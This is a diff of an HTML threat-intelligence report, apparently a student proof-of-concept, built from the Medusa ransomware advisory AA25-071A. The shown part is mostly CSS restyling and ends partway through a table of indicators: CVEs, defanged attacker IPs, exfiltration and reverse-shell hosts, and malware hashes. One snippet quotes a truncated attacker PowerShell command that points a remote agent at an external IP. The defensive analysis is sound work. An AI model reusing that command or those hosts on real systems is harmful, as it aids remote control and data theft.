@@ -6,190 +6,348 @@
   <title>CTI-Verify Report — AA25-071A_medusa</title>
   <style>
     :root {
-      --bg: #f5f7fa;
-      --surface: #ffffff;
-      --ink: #17212b;
-      --muted: #5a6875;
-      --border: #d8e0e8;
-      --ioc-bg: #dbeafe;
-      --ioc-fg: #1e40af;
-      --ttp-bg: #ccfbf1;
-      --ttp-fg: #115e59;
-      --benign-bg: #fef3c7;
-      --benign-fg: #92400e;
-      --accent: #0f3a60;
-      --ok: #15803d;
-      --err: #b91c1c;
+      --bg: #070D19;
+      --surface: #0F172A;
+      --surface-2: #111C30;
+      --border: #1E293B;
+      --border-hi: #334155;
+      --ink: #E2E8F0;
+      --heading: #F8FAFC;
+      --muted: #94A3B8;
+      --dim: #64748B;
+      --teal: #14B8A6;
+      --teal-soft: rgba(20, 184, 166, 0.14);
+      --emerald: #10B981;
+      --emerald-soft: rgba(16, 185, 129, 0.16);
+      --sky: #38BDF8;
+      --sky-soft: rgba(56, 189, 248, 0.15);
+      --amber: #F59E0B;
+      --amber-soft: rgba(245, 158, 11, 0.16);
+      --rose: #F43F5E;
+      --rose-soft: rgba(244, 63, 94, 0.16);
+      --violet: #A78BFA;
+      --violet-soft: rgba(167, 139, 250, 0.15);
+      --mono: ui-monospace, SFMono-Regular, Menlo, Consolas, "Liberation Mono", monospace;
     }
     * { box-sizing: border-box; }
+    html { scroll-behavior: smooth; }
     body {
       margin: 0;
-      font-family: "Segoe UI", system-ui, -apple-system, sans-serif;
+      font-family: ui-sans-serif, system-ui, -apple-system, "Segoe UI", Roboto, sans-serif;
       background: var(--bg);
       color: var(--ink);
       line-height: 1.5;
+      color-scheme: dark;
     }
-    header {
-      background: linear-gradient(135deg, #0f2942 0%, #164e63 100%);
-      color: #fff;
-      padding: 24px 32px;
+    .topbar {
+      position: sticky;
+      top: 0;
+      z-index: 40;
+      height: 54px;
+      padding: 0 24px;
+      background: rgba(7, 13, 25, 0.9);
+      backdrop-filter: blur(12px);
+      -webkit-backdrop-filter: blur(12px);
+      border-bottom: 1px solid var(--border);
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 16px;
+    }
+    .brand {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      font-weight: 700;
+      color: var(--heading);
+      font-size: 0.92rem;
+      white-space: nowrap;
+    }
+    .brand-dot {
+      width: 9px;
+      height: 9px;
+      border-radius: 999px;
+      background: var(--teal);
+      box-shadow: 0 0 10px var(--teal);
+    }
+    .brand span { color: var(--teal); }
+    .topnav {
+      display: flex;
+      align-items: center;
+      gap: 4px;
+      overflow-x: auto;
+    }
+    .topnav a {
+      color: var(--muted);
+      text-decoration: none;
+      font-size: 0.8rem;
+      font-weight: 600;
+      padding: 6px 11px;
+      border-radius: 7px;
+      white-space: nowrap;
+      transition: background 120ms ease, color 120ms ease;
+    }
+    .topnav a:hover { background: var(--surface); color: var(--heading); }
+    .status-pill {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      padding: 4px 10px;
+      border-radius: 999px;
+      font-size: 0.72rem;
+      font-weight: 600;
+      background: var(--emerald-soft);
+      color: #6EE7B7;
+      border: 1px solid rgba(16, 185, 129, 0.35);
+      white-space: nowrap;
+    }
+    .hero {
+      max-width: 1320px;
+      margin: 0 auto;
+      padding: 28px 24px 18px;
       display: flex;
       justify-content: space-between;
       align-items: center;
-      flex-wrap: wrap;
-      gap: 16px;
+      flex-wrap: nowrap;
+      gap: 24px;
+      border-bottom: 1px solid var(--border);
     }
-    header h1 { margin: 0 0 6px; font-size: 1.55rem; }
-    header .subtitle { color: #cbd5e1; font-size: 0.9rem; margin: 0; }
-    .badge {
-      display: inline-block;
-      margin-top: 8px;
-      padding: 3px 10px;
-      border-radius: 999px;
-      font-size: 0.75rem;
-      font-weight: 600;
-      background: rgba(254, 243, 199, 0.95);
-      color: #92400e;
+    .hero > div:first-child {
+      flex: 1 1 auto;
+      min-width: 0;
     }
-    .summary-badge {
-      background: rgba(255, 255, 255, 0.12);
-      border: 1px solid rgba(255, 255, 255, 0.28);
-      border-radius: 10px;
-      padding: 10px 16px;
+    .hero .subtitle {
+      overflow-wrap: anywhere;
+    }
+    .hero h1 {
+      margin: 0;
+      font-size: 1.55rem;
+      letter-spacing: -0.02em;
+      color: var(--heading);
+    }
+    .hero h1 code {
+      font-family: var(--mono);
+      font-size: 1.35rem;
+      color: var(--teal);
+      background: transparent;
+    }
+    .subtitle {
+      margin: 6px 0 0;
+      color: var(--muted);
       font-size: 0.82rem;
-      text-align: right;
-      min-width: 220px;
     }
-    .summary-badge strong { color: #5eead4; }
-    main { max-width: 1240px; margin: 24px auto; padding: 0 20px 48px; }
+    .badge-row { display: flex; flex-wrap: wrap; gap: 8px; margin-top: 10px; }
+    .meta-badge {
+      display: inline-flex;
+      align-items: center;
+      padding: 3px 9px;
+      border-radius: 999px;
+      font-size: 0.71rem;
+      font-weight: 600;
+      background: var(--surface);
+      border: 1px solid var(--border-hi);
+      color: var(--muted);
+    }
+    .meta-badge.teal { background: var(--teal-soft); border-color: rgba(20, 184, 166, 0.35); color: #5EEAD4; }
+    .summary-badge {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      padding: 12px 16px;
+      font-size: 0.8rem;
+      color: var(--muted);
+      min-width: 240px;
+      flex-shrink: 0;
+      display: grid;
+      gap: 4px;
+    }
+    .summary-badge div { display: flex; justify-content: space-between; gap: 16px; }
+    .summary-badge strong { color: #6EE7B7; font-family: var(--mono); }
+    main { max-width: 1320px; margin: 22px auto; padding: 0 24px 60px; }
     .kpi-grid {
       display: grid;
-      grid-template-columns: repeat(auto-fit, minmax(175px, 1fr));
-      gap: 14px;
-      margin-bottom: 24px;
+      grid-template-columns: repeat(auto-fit, minmax(185px, 1fr));
+      gap: 12px;
+      margin-bottom: 20px;
     }
     .kpi {
       background: var(--surface);
       border: 1px solid var(--border);
-      border-radius: 10px;
-      padding: 16px;
-      box-shadow: 0 1px 2px rgba(15, 41, 66, 0.05);
+      border-radius: 12px;
+      padding: 15px 16px;
     }
-    .kpi .label { font-size: 0.76rem; color: var(--muted); text-transform: uppercase; letter-spacing: 0.04em; }
-    .kpi .value { font-size: 1.65rem; font-weight: 700; margin-top: 4px; color: var(--accent); }
-    .kpi .value.ok { color: var(--ok); }
-    .kpi .value.err { color: var(--err); }
-    .kpi .sub { font-size: 0.78rem; color: var(--muted); margin-top: 2px; }
+    .kpi .label { font-size: 0.7rem; color: var(--dim); text-transform: uppercase; letter-spacing: 0.06em; font-weight: 700; }
+    .kpi .value { font-size: 1.55rem; font-weight: 700; margin-top: 5px; color: var(--heading); font-family: var(--mono); }
+    .kpi .value.ok { color: #34D399; }
+    .kpi .value.err { color: #FB7185; }
+    .kpi .sub { font-size: 0.74rem; color: var(--muted); margin-top: 3px; }
     section.card {
       background: var(--surface);
       border: 1px solid var(--border);
-      border-radius: 10px;
-      padding: 20px 24px;
-      margin-bottom: 20px;
-      box-shadow: 0 1px 2px rgba(15, 41, 66, 0.04);
+      border-radius: 12px;
+      padding: 20px 22px;
+      margin-bottom: 18px;
+      scroll-margin-top: 72px;
     }
     section.card h2 {
-      margin: 0 0 12px;
-      font-size: 1.15rem;
-      color: var(--accent);
+      margin: 0 0 14px;
+      font-size: 1rem;
+      font-weight: 700;
+      color: var(--heading);
       border-bottom: 1px solid var(--border);
-      padding-bottom: 8px;
+      padding-bottom: 10px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+    }
+    .count-tag {
+      font-family: var(--mono);
+      font-size: 0.74rem;
+      font-weight: 600;
+      color: #5EEAD4;
+      background: var(--teal-soft);
+      border: 1px solid rgba(20, 184, 166, 0.3);
+      padding: 2px 9px;
+      border-radius: 999px;
     }
     .toolbar {
       display: flex;
       flex-wrap: wrap;
       align-items: center;
       justify-content: space-between;
-      gap: 12px;
+      gap: 10px;
       margin-bottom: 12px;
     }
-    .toggle-group { display: flex; flex-wrap: wrap; gap: 10px; }
+    .toggle-group { display: flex; flex-wrap: wrap; gap: 8px; }
     .toggle-btn {
       display: inline-flex;
       align-items: center;
-      gap: 6px;
-      padding: 5px 12px;
+      gap: 7px;
+      padding: 6px 12px;
       border-radius: 999px;
-      border: 1px solid var(--border);
-      background: #fff;
-      font-size: 0.83rem;
+      border: 1px solid var(--border-hi);
+      background: var(--bg);
+      color: var(--muted);
+      font-size: 0.78rem;
+      font-weight: 600;
       cursor: pointer;
       user-select: none;
+      transition: border-color 140ms ease, color 140ms ease, background 140ms ease;
     }
-    .toggle-btn.active { border-color: var(--accent); background: #eff6ff; font-weight: 600; }
-    .swatch { width: 12px; height: 12px; border-radius: 3px; display: inline-block; border: 1px solid rgba(0,0,0,0.12); }
-    .swatch.ioc { background: var(--ioc-bg); }
-    .swatch.ttp { background: var(--ttp-bg); }
-    .swatch.benign { background: var(--benign-bg); }
+    .toggle-btn:hover { color: var(--heading); }
+    .toggle-btn.active { border-color: var(--teal); background: var(--teal-soft); color: #5EEAD4; }
+    .swatch { width: 9px; height: 9px; border-radius: 999px; display: inline-block; }
+    .swatch.ioc { background: var(--sky); }
+    .swatch.ttp { background: var(--emerald); }
+    .swatch.benign { background: var(--amber); }
     .source-box {
       white-space: pre-wrap;
-      font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
-      font-size: 0.82rem;
-      line-height: 1.6;
-      background: #f8fafc;
+      font-family: var(--mono);
+      font-size: 0.8rem;
+      line-height: 1.65;
+      background: #060B15;
       border: 1px solid var(--border);
-      border-radius: 8px;
-      padding: 16px;
+      border-radius: 10px;
+      padding: 16px 18px;
       max-height: 520px;
       overflow-y: auto;
+      color: #CBD5E1;
     }
-    mark.hl-ioc { background: var(--ioc-bg); color: var(--ioc-fg); padding: 1px 4px; border-radius: 4px; font-weight: 600; }
-    mark.hl-ttp { background: var(--ttp-bg); color: var(--ttp-fg); padding: 1px 4px; border-radius: 4px; }
-    mark.hl-benign { background: var(--benign-bg); color: var(--benign-fg); padding: 1px 4px; border-radius: 4px; text-decoration: line-through; }
-    .hide-ioc mark.hl-ioc { background: transparent; color: inherit; font-weight: inherit; padding: 0; }
-    .hide-ttp mark.hl-ttp { background: transparent; color: inherit; padding: 0; }
-    .hide-benign mark.hl-benign { background: transparent; color: inherit; text-decoration: none; padding: 0; }
-    table { width: 100%; border-collapse: collapse; font-size: 0.86rem; }
-    th, td { text-align: left; padding: 8px 10px; border-bottom: 1px solid var(--border); vertical-align: top; }
-    th { background: #f1f5f9; font-weight: 600; color: var(--accent); position: sticky; top: 0; }
-    tr:hover td { background: #f8fafc; }
+    mark.hl-ioc { background: rgba(56, 189, 248, 0.22); color: #7DD3FC; padding: 1px 4px; border-radius: 4px; font-weight: 600; border: 1px solid rgba(56, 189, 248, 0.35); }
+    mark.hl-ttp { background: rgba(16, 185, 129, 0.20); color: #6EE7B7; padding: 1px 4px; border-radius: 4px; border: 1px solid rgba(16, 185, 129, 0.32); }
+    mark.hl-benign { background: rgba(245, 158, 11, 0.16); color: #FCD34D; padding: 1px 4px; border-radius: 4px; text-decoration: line-through; border: 1px solid rgba(245, 158, 11, 0.28); }
+    .hide-ioc mark.hl-ioc { background: transparent; color: inherit; font-weight: inherit; padding: 0; border: none; }
+    .hide-ttp mark.hl-ttp { background: transparent; color: inherit; padding: 0; border: none; }
+    .hide-benign mark.hl-benign { background: transparent; color: inherit; text-decoration: none; padding: 0; border: none; }
+    .table-wrap { overflow-x: auto; border: 1px solid var(--border); border-radius: 10px; }
+    table { width: 100%; border-collapse: collapse; font-size: 0.82rem; }
+    th, td { text-align: left; padding: 9px 12px; border-bottom: 1px solid var(--border); vertical-align: top; }
+    th { background: #0B1324; font-weight: 700; color: var(--muted); font-size: 0.72rem; text-transform: uppercase; letter-spacing: 0.05em; position: sticky; top: 0; }
+    tbody tr:last-child td { border-bottom: none; }
+    tbody tr:hover td { background: rgba(20, 184, 166, 0.05); }
     tr.hidden-row { display: none; }
-    code { font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; font-size: 0.82rem; }
+    code { font-family: var(--mono); font-size: 0.78rem; color: #E2E8F0; background: rgba(2, 6, 23, 0.6); padding: 2px 5px; border-radius: 4px; word-break: break-all; }
     .pill {
       display: inline-block;
-      padding: 2px 7px;
+      padding: 2px 8px;
       border-radius: 999px;
-      font-size: 0.74rem;
-      font-weight: 600;
+      font-size: 0.69rem;
+      font-weight: 700;
       text-transform: uppercase;
+      letter-spacing: 0.03em;
+      white-space: nowrap;
     }
-    .pill.ioc { background: var(--ioc-bg); color: var(--ioc-fg); }
-    .pill.ttp { background: var(--ttp-bg); color: var(--ttp-fg); }
-    .pill.benign { background: var(--benign-bg); color: var(--benign-fg); }
-    .pill.review { background: #e0e7ff; color: #3730a3; }
-    .snippet { color: #334155; font-size: 0.81rem; max-width: 440px; }
+    .pill.ioc { background: var(--sky-soft); color: #7DD3FC; border: 1px solid rgba(56, 189, 248, 0.3); }
+    .pill.ttp { background: var(--emerald-soft); color: #6EE7B7; border: 1px solid rgba(16, 185, 129, 0.3); }
+    .pill.benign { background: var(--amber-soft); color: #FCD34D; border: 1px solid rgba(245, 158, 11, 0.3); }
+    .pill.review { background: var(--violet-soft); color: #DDD6FE; border: 1px solid rgba(167, 139, 250, 0.3); }
+    .snippet { color: #94A3B8; font-size: 0.79rem; max-width: 440px; }
+    .snippet strong { color: #CBD5E1; }
     .search-input {
-      padding: 6px 12px;
-      border: 1px solid var(--border);
-      border-radius: 6px;
-      font-size: 0.85rem;
-      min-width: 240px;
+      padding: 7px 12px;
+      border: 1px solid var(--border-hi);
+      border-radius: 8px;
+      background: var(--bg);
+      color: var(--ink);
+      font-size: 0.82rem;
+      min-width: 260px;
+      outline: none;
     }
+    .search-input:focus { border-color: var(--teal); }
     .btn {
       padding: 6px 14px;
-      border: 1px solid var(--accent);
-      background: var(--accent);
-      color: #fff;
-      border-radius: 6px;
-      font-size: 0.84rem;
+      border: 1px solid var(--teal);
+      background: var(--teal-soft);
+      color: #5EEAD4;
+      border-radius: 8px;
+      font-size: 0.8rem;
+      font-weight: 600;
       cursor: pointer;
     }
-    .btn.secondary { background: #fff; color: var(--accent); }
-    details summary { cursor: pointer; font-weight: 600; color: var(--accent); padding: 6px 0; }
-    footer { text-align: center; color: var(--muted); font-size: 0.8rem; margin-top: 32px; }
+    .btn:hover { background: rgba(20, 184, 166, 0.24); }
+    details summary { cursor: pointer; font-weight: 600; color: #5EEAD4; padding: 4px 0; font-size: 0.85rem; }
+    .empty { color: var(--dim); font-size: 0.84rem; margin: 0; }
+    td.nowrap, th.nowrap { white-space: nowrap; }
+    @media (max-width: 860px) {
+      .hero { flex-wrap: wrap; }
+    }
+    footer { text-align: center; color: var(--dim); font-size: 0.76rem; margin-top: 28px; }
+    ::-webkit-scrollbar { width: 8px; height: 8px; }
+    ::-webkit-scrollbar-track { background: #070D19; }
+    ::-webkit-scrollbar-thumb { background: #1E293B; border-radius: 999px; }
+    ::-webkit-scrollbar-thumb:hover { background: #334155; }
   </style>
 </head>
 <body>
-  <header>
+  <nav class="topbar">
+    <div class="brand">
+      <span class="brand-dot"></span>
+      CTI-Verify <span>v4.4</span>
+    </div>
+    <div class="topnav">
+      <a href="#evidence">Evidence</a>
+      <a href="#iocs">Verified IoCs</a>
+      <a href="#ttps">ATT&amp;CK TTPs</a>
+      <a href="#filtered">Suppressed FPs</a>
+      <a href="#review">Needs Review</a>
+    </div>
+    <div class="status-pill">0 STIX Err · 100.0% Grounded</div>
+  </nav>
+
+  <header class="hero">
     <div>
-      <h1>CTI-Verify Report: AA25-071A_medusa</h1>
-      <p class="subtitle">Source: C:\Users\Lysander\Downloads\Stage1_GroupO_ExplainableHybridCTI-v3\05_Data_or_Sample_Input\advisories\AA25-071A_medusa.txt | Verifier: attack_bert | Generated: 2027-01-01 13:58:39 UTC</p>
-      <span class="badge">PRELIMINARY PROOF-OF-CONCEPT / EXPECTED OUTPUT — IDB30102 GROUP O</span>
+      <h1>Advisory Report: <code>AA25-071A_medusa</code></h1>
+      <p class="subtitle">Source: C:\Users\Lysander\Downloads\Stage1_GroupO_ExplainableHybridCTI-v3\05_Data_or_Sample_Input\advisories\AA25-071A_medusa.txt &bull; Verifier: attack_bert &bull; Generated: 2027-01-01 16:25:31 UTC</p>
+      <div class="badge-row">
+        <span class="meta-badge teal">Offline CPU · Mode C Default</span>
+        <span class="meta-badge">Preliminary Proof-of-Concept · IDB30102 Group O</span>
+      </div>
     </div>
     <div class="summary-badge">
-      <div><strong>STIX 2.1:</strong> 0 schema errors</div>
-      <div><strong>Grounding:</strong> 100.0% span-verified</div>
-      <div><strong>Mode C Runtime:</strong> 7.08s (Offline CPU)</div>
+      <div><span>STIX 2.1 Gate</span><strong>0 errors</strong></div>
+      <div><span>Span Grounding</span><strong>100.0%</strong></div>
+      <div><span>Runtime</span><strong>6.74s</strong></div>
     </div>
   </header>
 
@@ -198,10 +356,10 @@
       <div class="kpi">
         <div class="label">Verified IoCs Retained</div>
         <div class="value">34</div>
-        <div class="sub">Passed MISP warninglist gate</div>
+        <div class="sub">Passed MISP &amp; LOLRMM gates</div>
       </div>
       <div class="kpi">
-        <div class="label">Benign IoCs Filtered</div>
+        <div class="label">Benign IoCs Suppressed</div>
         <div class="value">8</div>
         <div class="sub">Quarantined with rule rationale</div>
       </div>
@@ -218,17 +376,17 @@
       <div class="kpi">
         <div class="label">Evidence Grounding</div>
         <div class="value ok">100.0%</div>
-        <div class="sub">Valid [start, end] char offsets</div>
+        <div class="sub">Exact [start, end] offsets</div>
       </div>
       <div class="kpi">
         <div class="label">Processing Runtime</div>
-        <div class="value">7.08s</div>
-        <div class="sub">Offline CPU-only (Mode C)</div>
+        <div class="value">6.74s</div>
+        <div class="sub">Offline CPU-only pipeline</div>
       </div>
     </div>
 
-    <section class="card">
-      <h2>1. Highlighted Source Advisory (Evidence-Span Attribution)</h2>
+    <section id="evidence" class="card">
+      <h2>1. Highlighted Source Advisory (Evidence-Span Attribution) <span class="count-tag">attack_bert</span></h2>
       <div class="toolbar">
         <div class="toggle-group">
           <button type="button" class="toggle-btn active" data-toggle="ioc" onclick="toggleHighlight('ioc', this)">
@@ -241,7 +399,7 @@
             <i class="swatch benign"></i> Benign Filtered (8)
           </button>
         </div>
-        <span style="font-size:0.8rem;color:var(--muted);">Click badges above to toggle highlight layers</span>
+        <span style="font-size:0.78rem;color:var(--dim);">Click pills to toggle highlight layers</span>
       </div>
       <div id="source-box" class="source-box">#StopRansomware: Medusa Ransomware
 Advisory at a Glance
@@ -616,1340 +774,1348 @@ A Tale of Two SOCs: Insights From Two Red Team Assessments
 </div>
     </section>
 
-    <section class="card">
-      <h2>2. Verified IoCs (34)</h2>
+    <section id="iocs" class="card">
+      <h2>2. Verified IoCs <span class="count-tag">34</span></h2>
       
-      <table>
-        <thead>
-          <tr>
-            <th>Type</th>
-            <th>Normalized Value</th>
-            <th>Raw Match</th>
-            <th>Char Span</th>
-            <th>Confidence</th>
-            <th>Evidence Sentence</th>
-          </tr>
-        </thead>
-        <tbody>
-          
-          <tr>
-            <td><span class="pill ioc">cve</span></td>
-            <td><code>CVE-2024-1709</code></td>
-            <td><code>CVE-2024-1709</code></td>
-            <td><code>[6208, 6221]</code></td>
-            <td>1.00</td>
-            <td class="snippet">- ScreenConnect vulnerability CVE-2024-1709 [ CWE-288: Authentication Bypass Using an Alternate Path or Channel ].</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">cve</span></td>
-            <td><code>CVE-2023-48788</code></td>
-            <td><code>CVE-2023-48788</code></td>
-            <td><code>[6336, 6350]</code></td>
-            <td>1.00</td>
-            <td class="snippet">- Fortinet EMS SQL injection vulnerability CVE-2023-48788 [ CWE 89: SQL Injection ].</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">cve</span></td>
-            <td><code>CVE-2025-10035</code></td>
-            <td><code>CVE-2025-10035</code></td>
-            <td><code>[6437, 6451]</code></td>
-            <td>1.00</td>
-            <td class="snippet">- (Updated, Aug. 18, 2026) Fortra GoAnywhere vulnerability CVE-2025-10035 [ CWE-502: Deserialization of Untrusted Data ].</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">cve</span></td>
-            <td><code>CVE-2026-1731</code></td>
-            <td><code>CVE-2026-1731</code></td>
-            <td><code>[6553, 6566]</code></td>
-            <td>1.00</td>
-            <td class="snippet">- (Updated, Aug. 18, 2026) BeyondTrust vulnerability CVE-2026-1731 [ CWE-78: OS Command Injection ].</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">ipv4</span></td>
-            <td><code>83.138.53.139</code></td>
-            <td><code>83.138.53.139</code></td>
-            <td><code>[12251, 12264]</code></td>
-            <td>0.85</td>
-            <td class="snippet">- $env:NZ_SERVER=&#34;83.138.53.139:80&#34;;$env:NZ_TLS=&#34;false&#34;;$env:NZ_CLIENT_SECRET=&#34;…&#34;; [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Ssl3 -bor [Net.SecurityProtocolType]::Tls -bor [Net.SecurityPro...</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">ipv4</span></td>
-            <td><code>143.244.47.89</code></td>
-            <td><code>143.244.47[.]89</code></td>
-            <td><code>[21347, 21362]</code></td>
-            <td>0.85</td>
-            <td class="snippet">143.244.47[.]89 | IP Address | IP used to access PHP Web Shell (Mullvad VPN)</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">ipv4</span></td>
-            <td><code>167.88.166.173</code></td>
-            <td><code>167.88.166[.]173</code></td>
-            <td><code>[21424, 21440]</code></td>
-            <td>0.85</td>
-            <td class="snippet">167.88.166[.]173 | IP Address | Ligolo proxy IP</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">url</span></td>
-            <td><code>https://3324.requestcatcher.com/hihi</code></td>
-            <td><code>https://3324.requestcatcher[.]com/hihi</code></td>
-            <td><code>[21472, 21510]</code></td>
-            <td>0.85</td>
-            <td class="snippet">https://3324.requestcatcher[.]com/hihi | URL | Additional URL associated with Ligolo commands</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">ipv4</span></td>
-            <td><code>143.110.243.154</code></td>
-            <td><code>143.110.243[.]154</code></td>
-            <td><code>[21566, 21583]</code></td>
-            <td>0.85</td>
-            <td class="snippet">143.110.243[.]154 aka erp.ranasons[.]com | IP Address &amp; URL | Exfiltration IP/domain</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">domain</span></td>
-            <td><code>erp.ranasons.com</code></td>
-            <td><code>erp.ranasons[.]com</code></td>
-            <td><code>[21588, 21606]</code></td>
-            <td>1.00</td>
-            <td class="snippet">143.110.243[.]154 aka erp.ranasons[.]com | IP Address &amp; URL | Exfiltration IP/domain</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">ipv4</span></td>
-            <td><code>185.238.231.16</code></td>
-            <td><code>185.238.231[.]16</code></td>
-            <td><code>[21651, 21667]</code></td>
-            <td>0.85</td>
-            <td class="snippet">185.238.231[.]16 | IP Address | IP used to access BeyondTrust session (ExpressVPN)</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">ipv4</span></td>
-            <td><code>23.234.89.195</code></td>
-            <td><code>23.234.89[.]195</code></td>
-            <td><code>[21734, 21749]</code></td>
-            <td>0.85</td>
-            <td class="snippet">23.234.89[.]195 | IP Address | IP used to access BeyondTrust session (Mullvad VPN)</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">ipv4</span></td>
-            <td><code>146.70.172.247</code></td>
-            <td><code>146.70.172[.]247</code></td>
-            <td><code>[21817, 21833]</code></td>
-            <td>0.85</td>
-            <td class="snippet">146.70.172[.]247 | IP Address | IP used to access BeyondTrust session (Mullvad VPN)</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">ipv4</span></td>
-            <td><code>155.2.215.71</code></td>
-            <td><code>155.2.215[.]71</code></td>
-            <td><code>[21901, 21915]</code></td>
-            <td>0.85</td>
-            <td class="snippet">155.2.215[.]71 | IP Address | IP used to access BeyondTrust session</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">ipv4</span></td>
-            <td><code>23.234.106.242</code></td>
-            <td><code>23.234.106[.]242</code></td>
-            <td><code>[21969, 21985]</code></td>
-            <td>0.85</td>
-            <td class="snippet">23.234.106[.]242 | IP Address | IP used to access BeyondTrust session (Mullvad VPN)</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">ipv4</span></td>
-            <td><code>23.234.93.112</code></td>
-            <td><code>23.234.93[.]112</code></td>
-            <td><code>[22053, 22068]</code></td>
-            <td>0.85</td>
-            <td class="snippet">23.234.93[.]112 | IP Address | IP used to access BeyondTrust session (Mullvad VPN)</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">ipv4</span></td>
-            <td><code>37.19.21.180</code></td>
-            <td><code>37.19.21[.]180</code></td>
-            <td><code>[22136, 22150]</code></td>
-            <td>1.00</td>
-            <td class="snippet">37.19.21[.]180 | IP Address | IP used to access BeyondTrust session (Mullvad VPN)</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">ipv4</span></td>
-            <td><code>155.2.215.69</code></td>
-            <td><code>155.2.215[.]69</code></td>
-            <td><code>[22218, 22232]</code></td>
-            <td>0.85</td>
-            <td class="snippet">155.2.215[.]69 | IP Address | IP used to access BeyondTrust session</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">ipv4</span></td>
-            <td><code>185.238.231.98</code></td>
-            <td><code>185.238.231[.]98</code></td>
-            <td><code>[22286, 22302]</code></td>
-            <td>0.85</td>
-            <td class="snippet">185.238.231[.]98 | IP Address | IP used to access BeyondTrust session (ExpressVPN)</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">ipv4</span></td>
-            <td><code>37.221.66.239</code></td>
-            <td><code>37.221.66[.]239</code></td>
-            <td><code>[22369, 22384]</code></td>
-            <td>1.00</td>
-            <td class="snippet">37.221.66[.]239 | IP Address | Bash TCP reverse shell destination</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">ipv4</span></td>
-            <td><code>185.135.86.185</code></td>
-            <td><code>185.135.86[.]185</code></td>
-            <td><code>[22435, 22451]</code></td>
-            <td>0.85</td>
-            <td class="snippet">185.135.86[.]185 | IP Address | IP associated with SimpleHelp session</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">ipv4</span></td>
-            <td><code>185.238.231.4</code></td>
-            <td><code>185.238.231[.]4</code></td>
-            <td><code>[22570, 22585]</code></td>
-            <td>0.85</td>
-            <td class="snippet">185.238.231[.]4 | IP Address | IP used to access BeyondTrust session (ExpressVPN)</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">ipv4</span></td>
-            <td><code>185.238.231.77</code></td>
-            <td><code>185.238.231[.]77</code></td>
-            <td><code>[22652, 22668]</code></td>
-            <td>0.85</td>
-            <td class="snippet">185.238.231[.]77 | IP Address | IP used to access BeyondTrust session (ExpressVPN)</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">ipv4</span></td>
-            <td><code>185.238.231.85</code></td>
-            <td><code>185.238.231[.]85</code></td>
-            <td><code>[22735, 22751]</code></td>
-            <td>0.85</td>
-            <td class="snippet">185.238.231[.]85 | IP Address | IP used to access BeyondTrust session (ExpressVPN)</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">ipv4</span></td>
-            <td><code>85.155.186.121</code></td>
-            <td><code>85.155.186[.]121</code></td>
-            <td><code>[22818, 22834]</code></td>
-            <td>1.00</td>
-            <td class="snippet">85.155.186[.]121 | IP Address | IP associated with SimpleHelp session</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">ipv4</span></td>
-            <td><code>94.156.67.145</code></td>
-            <td><code>94.156.67[.]145</code></td>
-            <td><code>[22990, 23005]</code></td>
-            <td>1.00</td>
-            <td class="snippet">94.156.67[.]145 | IP Address | IP associated with backdoor</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">md5</span></td>
-            <td><code>2c7f328feeb94608aaaf99ec70cb0323</code></td>
-            <td><code>2C7F328FEEB94608AAAF99EC70CB0323</code></td>
-            <td><code>[23162, 23194]</code></td>
-            <td>1.00</td>
-            <td class="snippet">j.exe | 2C7F328FEEB94608AAAF99EC70CB0323 | MeshAgent remote management tool</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">md5</span></td>
-            <td><code>d796259c44be852327623fd2e40c47f2</code></td>
-            <td><code>D796259C44BE852327623FD2E40C47F2</code></td>
-            <td><code>[23240, 23272]</code></td>
-            <td>1.00</td>
-            <td class="snippet">def.exe | D796259C44BE852327623FD2E40C47F2 | Rootkit</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">md5</span></td>
-            <td><code>4d0b6e3c9c33550a005e41663a1977cb</code></td>
-            <td><code>4D0B6E3C9C33550A005E41663A1977CB</code></td>
-            <td><code>[23301, 23333]</code></td>
-            <td>1.00</td>
-            <td class="snippet">nezha-agent.exe | 4D0B6E3C9C33550A005E41663A1977CB | Nezha monitoring agent</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">md5</span></td>
-            <td><code>eb05429d25fc57b476428cdb0a134b2f</code></td>
-            <td><code>eb05429d25fc57b476428cdb0a134b2f</code></td>
-            <td><code>[23373, 23405]</code></td>
-            <td>1.00</td>
-            <td class="snippet">mimilib.dll | eb05429d25fc57b476428cdb0a134b2f | Mimikatz password logger</td>
-          </tr>
-          
-          <tr>
-            <td><span class="pill ioc">md5</span></td>
-            <td><code>44370f5c977e415981febf7dbb87a85c</code></td>
